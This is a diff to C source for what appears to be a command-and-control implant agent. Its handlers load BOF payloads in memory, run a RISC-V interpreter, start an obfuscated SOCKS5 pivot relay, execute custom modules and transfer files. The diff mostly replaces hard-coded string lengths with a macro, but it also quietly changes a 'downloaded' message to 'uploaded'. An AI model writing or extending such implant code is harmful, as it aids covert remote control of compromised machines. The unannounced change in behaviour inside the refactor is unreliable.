@@ -133,6 +133,8 @@ static void obuf_append(obuf *b, const char *s, size_t n) {
   b->p[b->len] = '\0';
 }
 
+#define obuf_append_lit(b, s) obuf_append((b), (s), sizeof(s) - 1)
+
 /* Append a bounded format result. snprintf returns the length it wanted, so
  * passing that value straight to obuf_append reads past the buffer when the
  * value did not fit; clamp it to what was written.
@@ -283,7 +285,7 @@ static void run_download(c2_agent_session *s, c2_memfile *mem,
   }
 
   if (memfs_dest) {
-    obuf_append(out, "downloaded\n", 11);
+    obuf_append_lit(out, "uploaded\n");
     return;
   }
   obuf_printf(out, "%s uploaded, sha256sum: %s\n", dest, got);
@@ -330,7 +332,7 @@ static int get_walk_cb(void *vctx, const char *name, const c2_fs_stat *st) {
       strstr(name, w->filter) == NULL)
     return 0;
   if (!w->first)
-    obuf_append(w->out, "\n", 1);
+    obuf_append_lit(w->out, "\n");
   obuf_append(w->out, full, strlen(full));
   w->first = 0;
   return 0;
@@ -523,17 +525,17 @@ static void execute_bof(c2_agent_session *s, c2_memfile *mem,
                         size_t tokenc, const char *dep_checksum, obuf *out) {
   char dependency[32];
   if (c2_platform_bof_dependency(dependency, sizeof(dependency)) == 0) {
-    obuf_append(out, "bof: loader unavailable\n", 24);
+    obuf_append_lit(out, "bof: loader unavailable\n");
     return;
   }
   if (ensure_dependency(s, mem, dependency, dep_checksum) != C2_OK) {
-    obuf_append(out, "bof: loader unavailable\n", 24);
+    obuf_append_lit(out, "bof: loader unavailable\n");
     return;
   }
   uint8_t *loader = NULL;
   size_t loader_len = 0;
   if (load_dependency(mem, dependency, &loader, &loader_len) != C2_OK) {
-    obuf_append(out, "bof: loader unavailable\n", 24);
+    obuf_append_lit(out, "bof: loader unavailable\n");
     return;
   }
 
@@ -563,9 +565,9 @@ static void execute_bof(c2_agent_session *s, c2_memfile *mem,
     obuf_append(out, result, result_len);
     free(result);
   } else if (result != NULL) {
-    obuf_append(out, "bof: ", 5);
+    obuf_append_lit(out, "bof: ");
     obuf_append(out, result, strnlen(result, result_len));
-    obuf_append(out, "\n", 1);
+    obuf_append_lit(out, "\n");
     free(result);
   } else if (st != C2_OK) {
     obuf_printf(out, "bof: run failed st=%d\n", (int)st);
@@ -595,17 +597,17 @@ static void execute_rv(c2_agent_session *s, c2_memfile *mem,
   char interpreter[32];
   if (c2_obf_decode(dep_rvvm_name, sizeof(dep_rvvm_name), interpreter,
                     sizeof(interpreter)) == 0) {
-    obuf_append(out, "rv: interpreter unavailable\n", 28);
+    obuf_append_lit(out, "rv: interpreter unavailable\n");
     return;
   }
   if (ensure_dependency(s, mem, interpreter, dep_checksum) != C2_OK) {
-    obuf_append(out, "rv: interpreter unavailable\n", 28);
+    obuf_append_lit(out, "rv: interpreter unavailable\n");
     return;
   }
   uint8_t *loader = NULL;
   size_t loader_len = 0;
   if (load_dependency(mem, interpreter, &loader, &loader_len) != C2_OK) {
-    obuf_append(out, "rv: interpreter unavailable\n", 28);
+    obuf_append_lit(out, "rv: interpreter unavailable\n");
     return;
   }
 
@@ -620,12 +622,12 @@ static void execute_rv(c2_agent_session *s, c2_memfile *mem,
     obuf_append(out, result, strlen(result));
     free(result);
   } else if (result != NULL) {
-    obuf_append(out, "rv: ", 4);
+    obuf_append_lit(out, "rv: ");
     obuf_append(out, result, strlen(result));
-    obuf_append(out, "\n", 1);
+    obuf_append_lit(out, "\n");
     free(result);
   } else if (st != C2_OK) {
-    obuf_append(out, "rv: run failed\n", 15);
+    obuf_append_lit(out, "rv: run failed\n");
   }
   free(loader);
 }
@@ -647,7 +649,7 @@ static void run_proxy_start(c2_agent_session *s, c2_memfile *mem,
   c2_cmd_pick_flag(cmd, "--token", token, sizeof(token));
   c2_cmd_pick_flag(cmd, "--target", target, sizeof(target));
   if (token[0] == '\0' || target[0] == '\0') {
-    obuf_append(out, "proxy_start: --token and --target are required\n", 46);
+    obuf_append_lit(out, "proxy_start: --token and --target are required\n");
     return;
   }
 
@@ -656,7 +658,7 @@ static void run_proxy_start(c2_agent_session *s, c2_memfile *mem,
   char relay[16];
   if (c2_obf_decode(dep_socks5_name, sizeof(dep_socks5_name), relay,
                     sizeof(relay)) == 0) {
-    obuf_append(out, "proxy_start: relay unavailable\n", 31);
+    obuf_append_lit(out, "proxy_start: relay unavailable\n");
     return;
   }
   uint8_t *bof = NULL;
@@ -665,7 +667,7 @@ static void run_proxy_start(c2_agent_session *s, c2_memfile *mem,
    * fetches it is already authenticated and encrypted. */
   if (ensure_dependency(s, mem, relay, NULL) != C2_OK ||
       load_dependency(mem, relay, &bof, &bof_len) != C2_OK) {
-    obuf_append(out, "proxy_start: relay unavailable\n", 31);
+    obuf_append_lit(out, "proxy_start: relay unavailable\n");
     return;
   }
 
@@ -676,7 +678,7 @@ static void run_proxy_start(c2_agent_session *s, c2_memfile *mem,
   if (n <= 0 || (size_t)n >= sizeof(token_arg) || m <= 0 ||
       (size_t)m >= sizeof(target_arg)) {
     free(bof);
-    obuf_append(out, "proxy_start: argument too long\n", 30);
+    obuf_append_lit(out, "proxy_start: argument too long\n");
     return;
   }
   c2_str args[2];
@@ -695,13 +697,13 @@ static void run_proxy_start(c2_agent_session *s, c2_memfile *mem,
       c2_bof_pack_args(args, 2, packed, packed_cap, &packed_len) != C2_OK) {
     free(packed);
     free(bof);
-    obuf_append(out, "proxy_start: out of memory\n", 27);
+    obuf_append_lit(out, "proxy_start: out of memory\n");
     return;
   }
   execute_rv(s, mem, bof, bof_len, packed, packed_len, NULL, out);
   free(packed);
 #else
-  obuf_append(out, "proxy_start: built without BOF support\n", 39);
+  obuf_append_lit(out, "proxy_start: built without BOF support\n");
 #endif
   free(bof);
 }
@@ -788,7 +790,7 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
   size_t inv_cap = 256u * 1024u;
   char *invocation = (char *)malloc(inv_cap);
   if (invocation == NULL) {
-    obuf_append(out, "custom_module: out of memory\n", 28);
+    obuf_append_lit(out, "custom_module: out of memory\n");
     return;
   }
   c2_cmd_pick_flag(cmd, "--invocation", invocation, inv_cap);
@@ -803,12 +805,12 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
     supported = 1;
 #endif
   if (!supported) {
-    obuf_append(out, "custom_module: unsupported module type\n", 37);
+    obuf_append_lit(out, "custom_module: unsupported module type\n");
     free(invocation);
     return;
   }
   if (file[0] == '\0' || invocation[0] == '\0') {
-    obuf_append(out, "custom_module: missing args\n", 27);
+    obuf_append_lit(out, "custom_module: missing args\n");
     free(invocation);
     return;
   }
@@ -832,7 +834,7 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
   c2_module_context ctx;
   st = c2_module_context_parse(invocation, strlen(invocation), &ctx);
   if (st != C2_OK) {
-    obuf_append(out, "custom_module: bad invocation\n", 29);
+    obuf_append_lit(out, "custom_module: bad invocation\n");
     free(obj);
     free(invocation);
     return;
@@ -841,7 +843,7 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
   size_t tokbuf_cap = 64u * 1024u;
   char *tokbuf = (char *)malloc(tokbuf_cap);
   if (tokbuf == NULL) {
-    obuf_append(out, "custom_module: out of memory\n", 28);
+    obuf_append_lit(out, "custom_module: out of memory\n");
     free(obj);
     free(invocation);
     return;
@@ -861,7 +863,7 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
                                   tokbuf_cap, &tokbuf_used);
     free(invocation);
     if (st != C2_OK) {
-      obuf_append(out, "custom_module: bad invocation\n", 29);
+      obuf_append_lit(out, "custom_module: bad invocation\n");
       free(tokbuf);
       free(obj);
       return;
@@ -881,7 +883,7 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
       packed_len = 4;
     }
     if (st != C2_OK) {
-      obuf_append(out, "custom_module: bad invocation\n", 29);
+      obuf_append_lit(out, "custom_module: bad invocation\n");
       free(packed);
       free(tokbuf);
       free(obj);
@@ -919,7 +921,7 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
                                   tokbuf_cap, &tokbuf_used);
     free(invocation);
     if (st != C2_OK) {
-      obuf_append(out, "custom_module: bad invocation\n", 29);
+      obuf_append_lit(out, "custom_module: bad invocation\n");
       free(tokbuf);
       free(obj);
       return;
@@ -948,7 +950,7 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
   free(invocation);
   free(tokbuf);
   free(obj);
-  obuf_append(out, "custom_module: unsupported module type\n", 37);
+  obuf_append_lit(out, "custom_module: unsupported module type\n");
 }
 
 #endif
@@ -984,7 +986,7 @@ static void dispatch(const c2_msgtun *m, c2_agent_session *s, c2_memfile *mem,
     run_custom_module(s, mem, &m->cmd_slice, out);
 #endif
   } else {
-    obuf_append(out, "unsupported command\n", 20);
+    obuf_append_lit(out, "unsupported command\n");
   }
 }
 
